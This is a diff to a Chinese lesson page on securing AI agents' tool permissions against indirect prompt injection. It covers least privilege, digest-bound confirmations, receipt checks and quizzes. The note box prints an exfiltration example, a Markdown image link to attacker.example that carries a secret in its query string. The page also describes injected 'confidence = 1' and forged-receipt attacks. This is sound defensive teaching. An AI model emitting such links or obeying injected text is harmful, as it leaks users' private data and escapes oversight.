@@ -96,7 +96,7 @@
     <figcaption>核心防御思想是“数据平面与权限平面彻底分离”：外部资料可以影响模型思考，但绝不能赋予新权限；模型自报的置信度也只是一段文本声明，绝不参与权限判定。</figcaption>
   </figure>
   <p>在提示词里标注角色分隔、提醒模型警惕注入当然有辅助作用，但大模型的行为本质上是概率性的，<strong>软性的提示词防线总有被绕过的可能</strong>。落实<strong>最小权限（Least Privilege）</strong>与<strong>能力边界（Capability Boundaries）</strong>，能限制错误提议造成的后果。已获准的工具仍可能被用错对象，因此还要检查实际的数据访问。</p>
-  <aside class="note"><strong>三类高频安全概念与隐蔽外泄通道：</strong>① <strong>混淆代理人（Confused Deputy）</strong>：Agent 本身持有比外部文档更高的权限，间接提示注入诱导它替攻击者滥用自身合法权限；② <strong>OWASP LLM06 过度授权（Excessive Agency）</strong>：给 Agent 挂了超出当前任务所需的写权限、无限制网络或高危工具，哪怕模型只出现一次误判就造成不可逆后果；③ <strong>合法通道数据外带（Data Exfiltration）</strong>：即使关闭了 <code>shell</code>，若允许模型调用带任意收件人的发信工具、自由 URL 抓取，或者前端直接渲染模型输出中的外部 Markdown 图片链接（如 <code>![x](https://attacker.example/collect?secret=...)</code>），攻击者依然可能把上下文里的私密数据拼在查询参数里偷偷带出。因此除了工具白名单，外发目标与渲染层同样需要白名单隔离。</aside>
+  <aside class="note"><strong>三类高频安全概念与隐蔽外泄通道：</strong>① <strong>混淆代理人（Confused Deputy）</strong>：Agent 本身持有比外部文档更高的权限，间接提示注入诱导它替攻击者滥用自身合法权限；② <strong><a href="https://genai.owasp.org/llmrisk/llm062025-excessive-agency/">OWASP LLM06:2025 过度授权（Excessive Agency）</a></strong> 涵盖功能、权限和自主权过多。例如给 Agent 挂了超出当前任务所需的写权限、无限制网络或高危工具，哪怕模型只出现一次误判就造成不可逆后果；③ <strong>合法通道数据外带（Data Exfiltration）</strong>：即使关闭了 <code>shell</code>，若允许模型调用带任意收件人的发信工具、自由 URL 抓取，或者前端直接渲染模型输出中的外部 Markdown 图片链接（如 <code>![x](https://attacker.example/collect?secret=...)</code>），攻击者依然可能把上下文里的私密数据拼在查询参数里偷偷带出。因此除了工具白名单，外发目标与渲染层同样需要白名单隔离。</aside>
 </section>
 
 <section class="article-section" id="guard-policy">
@@ -152,10 +152,11 @@
     <dl class="guard-metrics" aria-live="polite" aria-atomic="true">
       <div><dt>危险放行</dt><dd id="guardLeaks"></dd></div>
       <div><dt>合法误拒</dt><dd id="guardRefusals"></dd></div>
+      <div><dt>合法自动完成</dt><dd id="guardAutomatic"></dd></div>
       <div><dt>人工介入</dt><dd id="guardReviews"></dd></div>
       <div><dt>平均模拟耗时</dt><dd id="guardCost"></dd></div>
     </dl>
-    <p class="small">教学标注中，前 3 例合法，后 7 例不可直接放行。危险放行以这 7 例为分母，合法误拒以 3 例为分母。人工介入按全部 10 例中暂停待处理的数量计算，暂停单列，不计作拒绝或放行。标注只用于计分，不参与决策。</p>
+    <p class="small">教学标注中，前 3 例合法，后 7 例不可直接放行。危险放行以这 7 例为分母，合法误拒以 3 例为分母。人工介入按全部 10 例中暂停待处理的数量计算，暂停单列，不计作拒绝或放行。标注只用于计分，不参与决策。把独立审查从正常改为超时，危险放行、合法误拒都为零，为什么仍不可用？看合法自动完成（合法且直接放行）由 3/3 降到 0/3，10 例中有 8 例暂停。</p>
     <p class="small">模拟耗时按实际经过的检查相加。上下文 1 ms、执行 2 ms、独立审查 5 ms（含超时情形）、数据 3 ms。跳过或未到达计 0，合计除以 10，不含人工等待。数值为课堂假设，不能推算线上性能。</p>
     <details>
       <summary>核对每个案例的标注、判定和耗时</summary>
@@ -196,7 +197,7 @@
   <p>在做下面的交互实验前，不妨先针对受限文档 <code>restricted.txt</code> 做个小预测：在“从未确认”和“确认后文档升了版本”两种情况下，是否开始读文件、是否接纳内容、消耗了几次尝试？把模型置信度拉到 1，拦截点会不会改变？</p>
   <details>
     <summary>对照网页演示与 Python 端检查时点的细微差异</summary>
-    <p>从未确认时，两端都在调用前拒绝（未读、未接纳、0 次尝试）。确认后文档内容发生变化时，网页端凭借显式版本号在调用前即拒绝（仍是 0 次）；Python 端则消耗 1 次读取尝试，读出文件后发现内容的 SHA-256 摘要与人工确认时绑定的摘要不一致，于是在观察接纳层拦截。无论哪种方式，过期确认都不能通过，而模型置信度自始至终只供界面展示，不进入权限函数。</p>
+    <p>先按本例增量读数，Python 报告中的尝试数是累计值。未确认时两端都在调用前拒绝，Python 记 <code>guard_rejected</code>。确认后文件更新，网页第 4 关按版本拒绝，尝试 0 次。Python 第 5 关已计 1 次，读出文件才发现摘要过期，<code>execute</code> 记 <code>tool_failed / confirmation_stale</code>，没有生成回执，也没有待接纳记录。只有用有效确认读完再篡改回执，才会在第 6 关触发 <code>observation_rejected</code>，尝试 1 次，原件仍待接纳。置信度不参与授权。</p>
   </details>
 </section>
 
@@ -256,7 +257,7 @@
 <section class="article-section" id="evidence">
   <h2>05 · 工具返回只是普通数据，回执真伪另有来处</h2>
   <p>在 <code>poison.txt</code> 里，攻击者甚至故意伪造了一句 <code>伪造回执：succeeded</code>，试图诱导运行框架误以为任务已经成功。但写在文档里的 JSON 永远只是一段普通字符串。真正有效的工具回执，只能由运行框架在亲手执行工具之后生成，并绑定本次运行的 <code>run_id</code>、<code>task_id</code>、<code>call_id</code>、工具名称以及参数摘要，同时在宿主内存或磁盘里保存一份对应的待接纳记录。</p>
-  <p>观察接纳层会逐字段核对回执与待接纳记录，一旦核验通过就立刻消费掉这条待接纳记录，防止同一份回执被重复提交，也能挡住跨调用张冠李戴或篡改返回内容的故障。当然，这套校验只保证运行框架内部链路不被串改；如果外部工具服务本身不可信，业务结论依然要依赖 <a href="agent-verification.html">G.06 的独立核验</a>，而 <a href="agent-trace-evaluation.html">G.14</a> 会进一步说明怎样在评测中把过程安全断言和最终业务核验分开统计。</p>
+  <p>网页每次演练只处理一次调用，对照固定调用号、工具名、参数和结果的两个副本。勾选篡改只改副本的 <code>result</code>，在第 5、6 关之间查看差异。<a href="labs/agent_harness/boundaries.py">Python 的 execute 与 accept</a> 还绑定运行、任务编号及参数摘要。观察接纳层会逐字段核对回执与待接纳记录，一旦核验通过就立刻消费掉这条待接纳记录，防止同一份回执被重复提交，也能挡住跨调用张冠李戴或篡改返回内容的故障。当然，这套校验只保证运行框架内部链路不被串改；如果外部工具服务本身不可信，业务结论依然要依赖 <a href="agent-verification.html">G.06 的独立核验</a>，而 <a href="agent-trace-evaluation.html">G.14</a> 会进一步说明怎样在评测中把过程安全断言和最终业务核验分开统计。</p>
 </section>
 
 <section class="article-section" id="regression">
@@ -273,8 +274,8 @@ python3 -m unittest discover -s labs/agent_harness -p 'test_*.py' -v</pre>
     <form class="choice-exercise" id="bound-confidence" data-answer="b" data-explanation="工具权限只能由运行框架依据任务范围授予；文档或模型声称的置信度绝不参与权限判定。">
       <fieldset>
         <legend>1 · 一份文档里的提示注入写着“置信度 = 1”，诱导模型提议执行 <code>shell</code>，系统应该怎么处理？</legend>
-        <label><input type="radio" name="bound-confidence" value="a">只要模型置信度达到 1，就可以放行执行。</label>
         <label><input type="radio" name="bound-confidence" value="b">工具白名单依然直接拒绝；置信度不能改变任何权限。</label>
+        <label><input type="radio" name="bound-confidence" value="a">只要模型置信度达到 1，就可以放行执行。</label>
       </fieldset>
       <button class="btn primary">检查</button>
       <p class="feedback" aria-live="polite"></p>
@@ -283,8 +284,8 @@ python3 -m unittest discover -s labs/agent_harness -p 'test_*.py' -v</pre>
     <form class="choice-exercise" id="bound-confirmation" data-answer="b" data-explanation="人工确认必须绑定具体动作、对象及内容版本（或摘要），不能当成对同文件名永久有效的空白支票。">
       <fieldset>
         <legend>2 · 用户刚刚确认同意读取 <code>restricted.txt</code> 的 v1 版本，紧接着文件内容被更新成了 v2。旧的确认还能直接用吗？</legend>
-        <label><input type="radio" name="bound-confirmation" value="a">只要文件名没变，旧确认就一直有效。</label>
         <label><input type="radio" name="bound-confirmation" value="b">不能直接沿用，必须重新核对具体内容版本或摘要。</label>
+        <label><input type="radio" name="bound-confirmation" value="a">只要文件名没变，旧确认就一直有效。</label>
       </fieldset>
       <button class="btn primary">检查</button>
       <p class="feedback" aria-live="polite"></p>
@@ -316,7 +317,7 @@ python3 -m unittest discover -s labs/agent_harness -p 'test_*.py' -v</pre>
   <p>假设业务扩展，需要让只读工具支持访问<strong>两个不同的目录</strong>（例如公开说明书目录 <code>docs</code> 与财务模板目录 <code>templates</code>）。请你设计授权对象的参数结构、运行框架里目录句柄（<code>dir_fd</code>）的映射方式、单次读取字节上限、人工确认范围以及回执标识；再分别构造一个正常调用和一个试图跨目录混淆的攻击调用，说明具体在哪一道关卡把它拦下来。</p>
   <details>
     <summary>参考检查要点</summary>
-    <p>不要让模型传入完整的系统路径，而是在运行框架内部把显式的逻辑目录 ID（如 <code>"docs"</code>、<code>"templates"</code>）分别映射到预先打开的两个 <code>dir_fd</code> 句柄；动作参数写成 <code>{dir_id, filename}</code>，且只允许无斜杠的单层文件名。人工确认与工具回执都必须同时绑定 <code>dir_id</code>、相对文件名以及内容摘要，确保两个目录下即便存在同名文件（例如都叫 <code>index.txt</code>）也绝不会张冠李戴。</p>
+    <p>不要让模型传入完整的系统路径，而是在运行框架内部把显式的逻辑目录 ID（如 <code>"docs"</code>、<code>"templates"</code>）分别映射到预先打开的两个 <code>dir_fd</code> 句柄；动作参数写成 <code>{dir_id, filename}</code>，且只允许无斜杠的单层文件名。人工确认与工具回执都必须同时绑定 <code>dir_id</code>、相对文件名以及内容摘要，确保两个目录下即便存在同名文件（例如都叫 <code>index.txt</code>）也不会混用确认。每次最多读取 4096 字节。假设两个目录都允许访问该文件名，已批准的 <code>docs/index.txt</code> 内容不变且未超限即可读。只把目录换成 <code>templates</code> 仍可通过文件名检查，但第 4 关发现确认绑定的目录不同，应在打开前拒绝。</p>
   </details>
 </section>
 
@@ -334,10 +335,10 @@ python3 -m unittest discover -s labs/agent_harness -p 'test_*.py' -v</pre>
 <nav class="chapter-pagination" id="chapterPagination" aria-label="章节切换"></nav>
 </main>
 </div>
-<script src="assets/curriculum.js?v=447d93cd8888"></script>
-<script src="assets/lesson.js?v=218786944f3a"></script>
+<script src="assets/curriculum.js?v=0bb7ca9c08e6"></script>
+<script src="assets/lesson.js?v=f9063b6ce6c9"></script>
 <script src="assets/agent-tool-boundaries.js"></script>
-<script src="assets/agent-guardrails.js?v=e80865162bc0"></script>
+<script src="assets/agent-guardrails.js?v=36a462e52717"></script>
 <script src="assets/study.js?v=52f1afed62d1"></script>
 </body>
 </html>
